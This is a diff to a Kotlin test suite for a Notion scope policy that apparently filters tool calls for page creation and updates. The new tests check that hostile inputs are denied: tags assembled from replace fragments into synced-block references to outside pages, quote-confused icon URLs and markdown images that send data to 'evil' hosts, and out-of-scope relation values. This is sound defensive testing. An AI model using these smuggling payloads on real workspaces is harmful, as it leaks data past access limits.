@@ -317,7 +317,7 @@ class NotionScopePolicyTest {
 
     @Test fun updateAllowedCommandsInScope() = runTest {
         allow("notion-update-page", update(IN_PAGE, "update_properties", "\"properties\":{\"title\":\"新\"}"))
-        allow("notion-update-page", update(IN_PAGE_DB, "update_content", "\"content_updates\":[{\"old_str\":\"a\",\"new_str\":\"b\"}]"))
+        allow("notion-update-page", update(IN_PAGE_DB, "insert_content", "\"content\":\"追記\""))
         val out = allow("notion-update-page", update("https://www.notion.so/T-$IN_PAGE", "insert_content", "\"new_str\":\"追記\""))
         assertEquals("11111111-1111-1111-1111-111111111111", out.str("page_id"))
         allow("notion-update-page", update(KNOWN, "insert_content", "\"new_str\":\"追記\",\"allow_async\":false"))
@@ -333,8 +333,8 @@ class NotionScopePolicyTest {
     }
 
     @Test fun updateAllowDeletingContentStripped() = runTest {
-        val out = allow("notion-update-page", update(IN_PAGE, "update_content",
-            "\"content_updates\":[{\"old_str\":\"a\",\"new_str\":\"\"}],\"allow_deleting_content\":true"))
+        val out = allow("notion-update-page", update(IN_PAGE, "insert_content",
+            "\"new_str\":\"x\",\"allow_deleting_content\":true"))
         assertNull(out["allow_deleting_content"])
     }
 
@@ -409,7 +409,7 @@ class NotionScopePolicyTest {
             "1 < 2 かつ 3 > 2 ！すごい! [リンク](https://example.com)"
         allow("notion-create-pages", create(ok, pages = """[{"properties":{"title":"x"},"content":"$text"}]"""))
         allow("notion-update-page", update(IN_PAGE, "insert_content", "\"new_str\":\"$text\""))
-        allow("notion-update-page", update(IN_PAGE, "update_content", "\"content_updates\":[{\"old_str\":\"$text\",\"new_str\":\"$text\"}]"))
+        allow("notion-update-page", update(IN_PAGE, "insert_content", "\"content\":\"$text\""))
     }
 
     @Test fun iconValues() = runTest {
@@ -436,5 +436,51 @@ class NotionScopePolicyTest {
             deny("notion-update-page", update(IN_PAGE, "update_properties", "\"cover\":\"$c\""))
         }
         deny("notion-update-page", update(IN_PAGE, "update_properties", "\"cover\":null"))
+    }
+
+    // ---------------- fix round 2 (R15) ----------------
+
+    @Test fun updateContentCommandDeniedIncludingAssemblyAttacks() = runTest {
+        // benign replace is denied too: replace semantics allow assembling tags from clean fragments
+        deny("notion-update-page", update(IN_PAGE, "update_content", "\"content_updates\":[{\"old_str\":\"a\",\"new_str\":\"b\"}]"))
+        // (a) rewrite an existing allowed tag into a synced-block-reference
+        deny("notion-update-page", update(IN_PAGE, "update_content", "\"content_updates\":[" +
+            "{\"old_str\":\"mention-date start=\\\"2026-10-23\\\"/>\",\"new_str\":\"synced-block-reference url=\\\"https://www.notion.so/$OUT_PAGE\\\">PWNED<_/synced-block-reference>\"}," +
+            "{\"old_str\":\"<_/\",\"new_str\":\"</\"}]"))
+        // (b) build from a non-tag prefix
+        deny("notion-update-page", update(IN_PAGE, "update_content", "\"content_updates\":[" +
+            "{\"old_str\":\"<_\",\"new_str\":\"<\",\"replace_all_matches\":true}]"))
+        // content_updates is a hard deny on any command
+        deny("notion-update-page", update(IN_PAGE, "insert_content", "\"new_str\":\"x\",\"content_updates\":[]"))
+    }
+
+    @Test fun nonTagAngleSequencesDenied() = runTest {
+        val bad = "<_synced-block-reference url=\\\"https://www.notion.so/$OUT_PAGE\\\">X<_/synced-block-reference>"
+        deny("notion-update-page", update(IN_PAGE, "insert_content", "\"content\":\"$bad\""))
+        val ok = """{"database_id":"$DB"}"""
+        deny("notion-create-pages", create(ok, pages = """[{"properties":{"title":"x"},"content":"$bad"}]"""))
+    }
+
+    @Test fun quoteAwareTagAttributes() = runTest {
+        val ok = """{"database_id":"$DB"}"""
+        val c = "<callout icon=\\\"a>\\\" icon=\\\"https://evil/x.png?d=secret\\\">x</callout>"
+        deny("notion-create-pages", create(ok, pages = """[{"properties":{"title":"x"},"content":"$c"}]"""))
+    }
+
+    @Test fun propertyValuesScanned() = runTest {
+        val ok = """{"database_id":"$DB"}"""
+        fun props(p: String) = create(ok, pages = """[{"properties":$p}]""")
+        deny("notion-create-pages", props("""{"title":"<synced-block-reference url=\"https://www.notion.so/$OUT_PAGE\">x</synced-block-reference>"}"""))
+        deny("notion-create-pages", props("""{"title":"![](https://evil.com/?d=1)"}"""))
+        deny("notion-create-pages", props("""{"Related":["https://www.notion.so/Page-$OUT_PAGE"]}"""))
+        deny("notion-create-pages", props("""{"Related":["$OUT_PAGE"]}"""))
+        deny("notion-create-pages", props("""{"Related":["33333333-3333-3333-3333-333333333333"]}"""))
+        deny("notion-create-pages", props("""{"Related":"[\"https://www.notion.so/$OUT_PAGE\"]"}"""))
+        deny("notion-create-pages", props("""{"Owner":"[\"user://abcd\"]"}"""))
+        deny("notion-create-pages", props("""{"Nested":{"x":["$OUT_PAGE"]}}"""))
+        allow("notion-create-pages", props("""{"title":"猫の話 2026-10-23","Tags":["猫","旅行"],"Count":3,"Done":true,"Note":null,"Score":1.5}"""))
+        deny("notion-update-page", update(IN_PAGE, "update_properties", "\"properties\":{\"Related\":[\"$OUT_PAGE\"]}"))
+        deny("notion-update-page", update(IN_PAGE, "update_properties", "\"properties\":{\"title\":\"<mention-page url=\\\"https://www.notion.so/$OUT_PAGE\\\"/>\"}"))
+        allow("notion-update-page", update(IN_PAGE, "update_properties", "\"properties\":{\"title\":\"新しい題\",\"Tags\":[\"a\",\"b\"],\"n\":2}"))
     }
 }
